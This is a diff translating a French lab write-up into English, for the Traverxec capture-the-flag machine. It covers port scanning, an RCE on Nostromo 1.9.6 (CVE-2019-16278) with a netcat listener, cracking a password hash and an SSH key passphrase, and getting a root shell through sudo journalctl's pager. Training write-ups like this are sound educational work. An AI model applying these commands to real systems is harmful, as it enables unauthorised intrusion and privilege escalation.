@@ -34,21 +34,21 @@ layout:
 
 ## Reconnaissance <a href="#reconnaissance" id="reconnaissance"></a>
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (2403).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2404).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- -sS --open -vvv -n -Pn --min-rate 5000 10.10.10.165 -oG allPorts
@@ -56,19 +56,19 @@ nmap -p- -sS --open -vvv -n -Pn --min-rate 5000 10.10.10.165 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2405).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard.
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (2406).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port version scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 <figure><img src="../../../.gitbook/assets/image (2407).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names into IP addresses via DNS, insert the domain name associated with its IP address into the `/etc/hosts` file.
 
 <figure><img src="../../../.gitbook/assets/{80C4E6F1-B1A0-447E-AC4C-4F918462D536}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -82,15 +82,15 @@ En utilisant `whatweb`, on identifie la version 1.9.6 de Nostromo :
 
 ## Nostromo Exploitation
 
-**Recherche d’Exploit** : Sur `searchploit`, trouve un exploit RCE pour Nostromo 1.9.6 (CVE-2019-16278).
+**Exploit Search**: On `searchploit`, find an RCE exploit for Nostromo 1.9.6 (CVE-2019-16278).
 
 <figure><img src="../../../.gitbook/assets/image (2408).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Télécharge le script sur GitHub.
+Download the script on GitHub.
 
 {% embed url="https://github.com/aN0mad/CVE-2019-16278-Nostromo_1.9.6-RCE" %}
 
-**Exécution du Script** : Utilise le script suivant pour exécuter des commandes sur le serveur
+**Script Execution**: Uses the following script to execute commands on the server
 
 ```python
 import argparse
@@ -151,9 +151,9 @@ sudo nc -nlvp 443
 
 <figure><img src="../../../.gitbook/assets/image (2411).png" alt=""><figcaption></figcaption></figure>
 
-#### Amélioration du Terminal
+#### Terminal Improvement
 
-Pour rendre le terminal interactif :
+To make the terminal interactive:
 
 ```bash
 script /dev/null -c bash
@@ -168,9 +168,9 @@ stty rows 44 columns 184
 
 ## Privilege Escalation: <a href="#elevation-de-privileges-suid" id="elevation-de-privileges-suid"></a>
 
-**Accès aux Fichiers de Configuration de Nostromo** :
+**Access to Nostromo Configuration Files**:
 
-Dans le fichier `nhttpd.conf`, on trouve une directive indiquant un fichier `.htpasswd` dans `/var/nostromo/conf` qui contient des informations d’authentification.
+In the `nhttpd.conf` file, there is a directive indicating a file `.htpasswd` in `/var/nostromo/conf` which contains authentication information.
 
 <figure><img src="../../../.gitbook/assets/image (2412).png" alt=""><figcaption></figcaption></figure>
 
@@ -178,9 +178,9 @@ Dans le fichier `nhttpd.conf`, on trouve une directive indiquant un fichier `.ht
 
 `david:$1$e7NfNpNi$A6nCwOTqrNR2oDuIKirRZ/`
 
-**Décryptage du Mot de Passe** :
+**Password Decryption**:
 
-Utilise `john` pour déchiffrer le mot de passe :
+Use `john` to crack the password:
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
@@ -193,36 +193,36 @@ john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ### Nostromo HomeDirs Configuration
 
 {% hint style="info" %}
-**Contexte :** Nostromo est configuré pour permettre aux utilisateurs d'héberger du contenu web dans un répertoire personnel spécifié, souvent sous la forme `public_www` dans leur répertoire personnel (`/home/[utilisateur]/public_www`). Cette configuration permet aux utilisateurs d'accéder à leurs propres pages via une URL comme `http://traverxec.htb/~[utilisateur]`.
+**Background:** Nostromo is configured to allow users to host web content in a specified home directory, often as `public_www` in their home directory (`/home/[utilisateur]/public_www`). This configuration allows users to access their own pages via a URL like `http://traverxec.htb/~[utilisateur]`.
 {% endhint %}
 
 <figure><img src="../../../.gitbook/assets/image (2415).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (2416).png" alt=""><figcaption></figcaption></figure>
 
-En parcourant ce fichier, on découvre également la mention d’un dossier `public_www` comme emplacement par défaut pour le contenu web des utilisateurs.
+Browsing this file, we also discover the mention of a `public_www` folder as the default location for users' web content.
 
 <figure><img src="../../../.gitbook/assets/image (2417).png" alt=""><figcaption></figcaption></figure>
 
-En accédant à `http://traverxec.htb/~david`, nous trouvons un dossier caché `protected-file-area` contenant un fichier `.tgz`.
+Going to `http://traverxec.htb/~david` we find a hidden folder `protected-file-area` containing a file `.tgz`.
 
 <figure><img src="../../../.gitbook/assets/{90879795-388B-44B2-9028-CA16D112CAE2}.png" alt=""><figcaption></figcaption></figure>
 
-**Téléchargement et Extraction du Contenu :**
+**Downloading and Extracting Content:**
 
-Télécharge le fichier `backup-ssh-identity-files.tgz` :
+Download the `backup-ssh-identity-files.tgz` file:
 
 <figure><img src="../../../.gitbook/assets/{FF58810F-36FF-466B-A751-D8B121742315}.png" alt=""><figcaption></figcaption></figure>
 
-Extrayons le contenu pour récupérer une clé SSH:
+Let's extract the contents to recover an SSH key:
 
 `tar -xzf backup-ssh-identity-files.tgz`
 
 <figure><img src="../../../.gitbook/assets/image (2418).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### **Décryptage de la Clé SSH :**
+### **SSH Key Decryption:**
 
-La clé SSH extraite est protégée par un mot de passe. Nous utilisons `ssh2john` pour convertir la clé au format utilisable par `john` et lançons une attaque par force brute :
+The extracted SSH key is password protected. We use `ssh2john` to convert the key to the format usable by `john` and launch a brute force attack:
 
 <figure><img src="../../../.gitbook/assets/{5368B79E-2E0F-45B7-8896-89E2EADC84F9}.png" alt="" width="371"><figcaption></figcaption></figure>
 
@@ -238,7 +238,7 @@ john -w:/usr/share/SecLists/Passwords/Leaked-Databases/rockyou.txt id_rsa.hash
 
 <figure><img src="../../../.gitbook/assets/image (2420).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Mot de passe trouvé : `hunter`.
+Password found: `hunter`.
 
 ```bash
 ssh -i id_rsa david@10.10.10.165
@@ -253,22 +253,22 @@ ssh -i id_rsa david@10.10.10.165
 ## Exploiting Journalctl:
 
 {% hint style="info" %}
-Nous avons trouvé un script, `server-stats.sh`, dans le répertoire `/bin`. Ce script est configuré pour exécuter la commande `/usr/bin/journalctl` avec des privilèges sudo. Cela signifie que nous pouvons exploiter cette commande pour obtenir des privilèges root
+We found a script, `server-stats.sh`, in the `/bin` directory. This script is configured to run the `/usr/bin/journalctl` command with sudo privileges. This means we can exploit this command to gain root privileges
 {% endhint %}
 
 <figure><img src="../../../.gitbook/assets/image (1141).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche de Vulnerability dans GTFOBins :**
+**Search for Vulnerability in GTFOBins:**
 
-* En consultant GTFOBins, nous découvrons que `journalctl` peut être utilisé pour élever des privilèges en lançant une commande shell.
+* Looking at GTFOBins, we discover that `journalctl` can be used to elevate privileges by issuing a shell command.
 
 {% embed url="https://gtfobins.github.io/gtfobins/journalctl/" %}
 
 <figure><img src="../../../.gitbook/assets/{8538B02D-B4A2-4564-8B19-6F13D68A4D62}.png" alt=""><figcaption></figcaption></figure>
 
-**Conditions d’Exécution :**
+**Conditions of Execution:**
 
-Pour déclencher cette exploitation, il faut restreindre la taille de la fenêtre de terminal afin d'activer le mode de pagination `less` dans `journalctl`. Ce mode permet d'exécuter des commandes shell via `!`.
+To trigger this exploitation, you must restrict the size of the terminal window in order to activate the `less` paging mode in `journalctl`. This mode allows you to execute shell commands via `!`.
 
 ```bash
 /usr/bin/sudo /usr/bin/journalctl -n5 -unostromo.service
@@ -276,7 +276,7 @@ Pour déclencher cette exploitation, il faut restreindre la taille de la fenêtr
 
 <figure><img src="../../../.gitbook/assets/image (1142).png" alt=""><figcaption></figcaption></figure>
 
-Une fois dans le mode `less`, entre la commande suivante pour obtenir un shell root :
+Once in `less` mode, enter the following command to obtain a root shell:
 
 ```bash
 !/bin/sh
